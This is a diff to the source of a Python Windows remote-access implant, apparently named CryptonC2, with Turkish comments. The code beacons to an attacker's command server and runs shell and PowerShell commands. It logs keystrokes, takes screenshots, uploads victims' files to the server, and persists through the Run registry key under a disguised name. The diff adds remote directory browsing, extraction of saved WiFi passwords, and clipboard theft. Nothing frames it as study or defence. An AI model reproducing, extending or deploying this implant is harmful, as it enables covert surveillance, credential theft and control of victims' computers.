@@ -2,15 +2,12 @@
 # -*- coding: utf-8 -*-
 """
 CryptonC2 Implant (Windows)
-- Kali'deki C2 sunucusuna HTTPS beacon atar (self-signed, dogrulama yok)
+- Kali'deki C2'ye HTTPS beacon (self-signed, dogrulama yok)
 - Komut calistirir (cmd / powershell)
-- Ekran goruntusu alir, dosya yukler/indirir
-- Klavye kaydi (keylogger) - saf ctypes, ek kutuphane yok
-- Kalicilik: HKCU Run anahtari (oturum acilirken otomatik baslar)
-
-Calistirma (Windows):  pythonw svchost32.py
-C2 sunucu bu dosyayi /implant.py uzerinden dagitirken {{C2_HOST}}
-yerine kendi IP'sini yazar.
+- Ekran goruntusu, dosya indir/yukle, keylogger, kalicilik
+- Dosya/klasor listeleme (ls), surecler, ag, WiFi sifreleri, pano
+- argv: [c2] -> "IP:PORT" veya "http(s)://IP:PORT" (ngrok tuzelini de
+  kapsar); verilmezse gomulu adres kullanilir.
 """
 
 import base64
@@ -29,12 +26,12 @@ import threading
 import time
 import urllib.request
 import urllib.error
+import urllib.parse
 
 C2_HOST = "{{C2_HOST}}"
-C2_URL_ARG = ""         # makro exe'yi baslatirken C2 URL'sini parametre verir
-C2_PORT = 8443          # HTTPS beacon
-HTTP_PORT = 8080        # dosya indirme / yukleme (implant.py burada)
-BEACON_INTERVAL = 5     # saniye
+C2_PORT = 8443
+C2_URL_ARG = ""          # makro exe'yi baslatirken C2 adresini verir
+BEACON_INTERVAL = 5      # saniye
 
 APP_DIR = os.path.join(os.environ.get("APPDATA", os.path.expanduser("~")),
                        "CryptonSvc")
@@ -50,6 +47,7 @@ def dbg(msg):
             fh.write(f"[{time.strftime('%Y-%m-%d %H:%M:%S')}] {msg}\n")
     except Exception:
         pass
+
 
 results = queue.Queue()     # C2'ye gonderilecek sonuc mesajlari
 keylog_buffer = []
@@ -101,7 +99,7 @@ def beacon(payload):
     req = urllib.request.Request(url, data=data, method="POST",
                                  headers={"Content-Type": "application/json",
                                           "User-Agent": "Mozilla/5.0"})
-    resp = urllib.request.urlopen(req, timeout=10, context=_ctx())
+    resp = urllib.request.urlopen(req, timeout=15, context=_ctx())
     body = resp.read().decode("utf-8", errors="replace")
     try:
         return json.loads(body).get("tasks", [])
@@ -109,21 +107,19 @@ def beacon(payload):
         return []
 
 
-def http_download(name, dest):
-    url = f"http://{C2_HOST}:{HTTP_PORT}/file/{name}"
-    urllib.request.urlretrieve(url, dest)   # http - dosya cekmek icin
+def https_download(name, dest):
+    url = f"https://{C2_HOST}:{C2_PORT}/file/{urllib.parse.quote(name)}"
+    urllib.request.urlretrieve(url, dest)   # ssl context ile
     return dest
 
 
-def http_upload(name, data):
-    url = f"http://{C2_HOST}:{HTTP_PORT}/upload?name={urllib.parse.quote(name)}&id={implant_id()}"
+def https_upload(name, data):
+    url = (f"https://{C2_HOST}:{C2_PORT}/upload?"
+           f"name={urllib.parse.quote(name)}&id={implant_id()}")
     req = urllib.request.Request(url, data=data, method="POST",
                                  headers={"Content-Type":
                                           "application/octet-stream"})
-    urllib.request.urlopen(req, timeout=30)
-
-
-import urllib.parse  # noqa: E402  (yukarida kullaniliyor)
+    urllib.request.urlopen(req, timeout=60, context=_ctx())
 
 
 # ---------------- keylogger (saf ctypes) ----------------
@@ -136,7 +132,6 @@ VK_MAP[0x20] = " "
 VK_MAP[0x0D] = "[ENTER]"
 VK_MAP[0x08] = "[BS]"
 VK_MAP[0x09] = "[TAB]"
-VK_MAP[0x0D] = "[ENTER]"
 VK_MAP[0xBA] = ";"
 VK_MAP[0xBB] = "="
 VK_MAP[0xBC] = ","
@@ -152,7 +147,6 @@ VK_MAP[0xDD] = "]"
 def _keylog_worker():
     global keylog_running
     user32 = ctypes.windll.user32
-    prev = {}
     while keylog_running and not die_flag.is_set():
         for vk, ch in VK_MAP.items():
             state = user32.GetAsyncKeyState(vk)
@@ -183,17 +177,76 @@ def flush_keylog():
 # ---------------- gorevler ----------------
 def run_shell(cmd, use_powershell=False):
     try:
-        if use_powershell:
-            cmd = ["powershell", "-nop", "-c", cmd]
-        else:
-            cmd = cmd
         r = subprocess.run(cmd, shell=not use_powershell,
-                           capture_output=True, timeout=60)
+                           capture_output=True, timeout=120)
         out = (r.stdout or b"").decode("utf-8", errors="replace")
         err = (r.stderr or b"").decode("utf-8", errors="replace")
-        return (out + err).strip()[:6000] or "(cikti yok)"
+        return (out + err).strip()[:12000] or "(cikti yok)"
     except Exception as e:
         return f"hata: {e}"
+
+
+def list_dir(path):
+    """Klasor icerigini duzenli metin olarak dondurur.
+    Satir formati: 'D<TAB>name' veya 'F<TAB>boyut<TAB>name' (GUI parse eder)."""
+    path = path.strip()
+    if not path:
+        path = os.path.expanduser("~")
+    path = os.path.expandvars(os.path.expanduser(path))
+    try:
+        entries = os.listdir(path)
+    except Exception as e:
+        return f"hata: {e}", None
+    dirs, files = [], []
+    for name in entries:
+        full = os.path.join(path, name)
+        try:
+            if os.path.isdir(full):
+                dirs.append(name)
+            else:
+                files.append((os.path.getsize(full), name))
+        except OSError:
+            files.append((0, name))
+    lines = [f"Klasor: {path}"]
+    lines.append("D\t..")
+    for d in sorted(dirs, key=str.lower):
+        lines.append(f"D\t{d}")
+    for size, f in sorted(files):
+        lines.append(f"F\t{size}\t{f}")
+    return "\n".join(lines[:2000]), path
+
+
+def wifi_passwords():
+    """Kayitli WiFi profillerinin sifrelerini toplar (yönetici gerekmez)."""
+    try:
+        out = subprocess.run(["netsh", "wlan", "show", "profiles"],
+                             capture_output=True, timeout=30)
+        text = out.stdout.decode("utf-8", errors="replace") + \
+            out.stdout.decode("cp857", errors="replace")
+        profiles = re.findall(r'All User Profile\s*:\s*(.+)', text) or \
+            re.findall(r'Tum Kullanici Profili\s*:\s*(.+)', text)
+        if not profiles:
+            # utf8/cp857 genelde sorunlu; ham ciktiyi dondur
+            raw = subprocess.run(["netsh", "wlan", "show", "profiles"],
+                                 capture_output=True, timeout=30)
+            return raw.stdout.decode("cp857", errors="replace")[:4000]
+        lines = []
+        for p in profiles:
+            p = p.strip()
+            r = subprocess.run(["netsh", "wlan", "show", "profile",
+                                f"name={p}", "key=clear"],
+                               capture_output=True, timeout=30)
+            t = r.stdout.decode("cp857", errors="replace")
+            m = re.search(r"Key Content\s*:\s*(.+)|Icerik Anahtari\s*:\s*(.+)",
+                          t)
+            key = (m.group(1) or m.group(2)).strip() if m else "(yok/acik degil)"
+            lines.append(f"{p} : {key}")
+        return "\n".join(lines)
+    except Exception as e:
+        return f"wifi hata: {e}"
+
+
+import re  # noqa: E402  (wifi_passwords icin)
 
 
 def take_screenshot():
@@ -210,7 +263,7 @@ def take_screenshot():
                        capture_output=True, timeout=30)
         if os.path.exists(path):
             with open(path, "rb") as fh:
-                http_upload(os.path.basename(path), fh.read())
+                https_upload(os.path.basename(path), fh.read())
             os.remove(path)
             return "ekran goruntusu gonderildi"
         return "ekran goruntusu alinamadi"
@@ -224,7 +277,7 @@ def download_file(path):
         path = os.path.expandvars(os.path.expanduser(path))
         with open(path, "rb") as fh:
             data = fh.read()
-        http_upload(os.path.basename(path), data)
+        https_upload(os.path.basename(path), data)
         return f"{path} gonderildi ({len(data)} bayt)"
     except Exception as e:
         return f"download hata: {e}"
@@ -235,7 +288,7 @@ def fetch_file(name):
     try:
         os.makedirs(APP_DIR, exist_ok=True)
         dest = os.path.join(APP_DIR, os.path.basename(name))
-        http_download(name, dest)
+        https_download(name, dest)
         return f"{name} indirildi -> {dest}"
     except Exception as e:
         return f"fetch hata: {e}"
@@ -261,15 +314,27 @@ def persist():
 
 
 def apply_c2_arg():
-    """argv[1] ile gelen C2 adresini uygula (exe ve .py icin ortak)."""
-    global C2_HOST, C2_URL_ARG
+    """argv[1] ile gelen C2 adresini uygula (exe ve .py icin ortak).
+    Kabul edilen formatlar: IP:PORT, host:port, http(s)://host[:port]"""
+    global C2_HOST, C2_PORT, C2_URL_ARG
     if len(sys.argv) > 1:
         C2_URL_ARG = sys.argv[1]
-        from urllib.parse import urlparse
-        if C2_URL_ARG.startswith("http"):
-            C2_HOST = urlparse(C2_URL_ARG).hostname or C2_HOST
+        a = C2_URL_ARG
+        if a.startswith("http"):
+            from urllib.parse import urlparse
+            u = urlparse(a)
+            C2_HOST = u.hostname or C2_HOST
+            if u.port:
+                C2_PORT = u.port
+        elif ":" in a:
+            host, _, port = a.rpartition(":")
+            C2_HOST = host
+            try:
+                C2_PORT = int(port)
+            except ValueError:
+                pass
         else:
-            C2_HOST = C2_URL_ARG.split("/")[0]
+            C2_HOST = a
 
 
 # ---------------- ana dongu ----------------
@@ -307,7 +372,28 @@ def run():
                                  "data": run_shell(arg)})
                 elif action == "ps":
                     results.put({"type": "exec", "cmd": f"PS> {arg}",
-                                 "data": run_shell(arg, use_powershell=True)})
+                                 "data": run_shell(["powershell", "-nop",
+                                                    "-c", arg],
+                                                   use_powershell=True)})
+                elif action == "ls":
+                    text, abspath = list_dir(arg)
+                    results.put({"type": "dirlist", "cmd": f"ls {arg}",
+                                 "data": text, "path": abspath or arg})
+                elif action == "tasklist":
+                    results.put({"type": "exec", "cmd": "tasklist",
+                                 "data": run_shell("tasklist")})
+                elif action == "netstat":
+                    results.put({"type": "exec", "cmd": "netstat -ano",
+                                 "data": run_shell("netstat -ano")})
+                elif action == "wifi":
+                    results.put({"type": "exec", "cmd": "wifi",
+                                 "data": wifi_passwords()})
+                elif action == "clip":
+                    results.put({"type": "exec", "cmd": "clipboard",
+                                 "data": run_shell(
+                                     ["powershell", "-nop", "-c",
+                                      "Get-Clipboard"],
+                                     use_powershell=True)})
                 elif action == "screenshot":
                     results.put({"type": "note",
                                  "data": take_screenshot()})
@@ -338,8 +424,8 @@ def run():
 if __name__ == "__main__":
     try:
         apply_c2_arg()
-        dbg(f"implant basladi (C2_HOST={C2_HOST}, arg={C2_URL_ARG}, "
-            f"frozen={getattr(sys, 'frozen', False)})")
+        dbg(f"implant basladi (C2_HOST={C2_HOST}:{C2_PORT}, "
+            f"arg={C2_URL_ARG}, frozen={getattr(sys, 'frozen', False)})")
         os.makedirs(APP_DIR, exist_ok=True)
         run()
     except KeyboardInterrupt:
